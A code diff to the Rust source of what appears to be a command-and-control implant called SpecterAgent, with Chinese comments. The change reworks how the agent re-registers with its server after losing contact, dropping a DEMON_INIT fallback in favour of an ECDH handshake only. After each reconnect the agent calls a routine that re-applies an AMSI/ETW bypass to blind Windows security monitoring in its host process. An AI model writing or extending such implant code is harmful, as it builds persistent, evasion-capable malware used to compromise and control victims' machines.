@@ -33,13 +33,11 @@ pub(super) const RECOVERY_BACKOFF_MAX_MS: u64 = 8_000;
 impl SpecterAgent {
     /// 清空所有依赖「旧会话」的本地状态，回到刚启动时的待注册状态。
     ///
-    /// 只重置能重新协商的三个字段：
+    /// 只重置能重新协商的两个字段：
     /// - `ecdh_session`：旧 `connection_id` 已不在服务端表里，必须丢弃；
-    /// - `ctr_offset`：DEMON_INIT 会重新同步共享 CTR，保留旧偏移会解不出包；
     /// - `callback_seq`：新会话的 seq 从 1 重新计，服务端按会话独立判重。
     pub(super) fn reset_session_state(&mut self) {
         self.ecdh_session = None;
-        self.ctr_offset = 0;
         self.callback_seq = 1;
     }
 
@@ -78,23 +76,13 @@ impl SpecterAgent {
                 return;
             }
 
-            // 两条注册路径互斥：配了 listener_pub_key 走 ECDH，否则走 DEMON_INIT。
-            let ecdh_mode = self.config.listener_pub_key.is_some();
-            let mode_name = if ecdh_mode { "ECDH" } else { "DEMON_INIT" };
-            let result = if ecdh_mode {
-                self.ecdh_init_handshake().await
-            } else {
-                self.init_handshake().await
-            };
-
-            match result {
+            match self.ecdh_init_handshake().await {
                 Ok(()) => {
                     // 每次重连都补一次 AMSI/ETW 补丁：宿主进程可能在离线期间
                     // 被还原，补丁失败只记警告，不阻断主循环。
                     self.apply_amsi_etw_bypass();
                     info!(
                         agent_id = format_args!("0x{:08X}", self.agent_id),
-                        mode = mode_name,
                         "re-registration complete — resuming main loop"
                     );
                     return;
@@ -102,7 +90,6 @@ impl SpecterAgent {
                 Err(error) => {
                     warn!(
                         agent_id = format_args!("0x{:08X}", self.agent_id),
-                        mode = mode_name,
                         backoff_ms,
                         %error,
                         "re-registration failed — retrying"
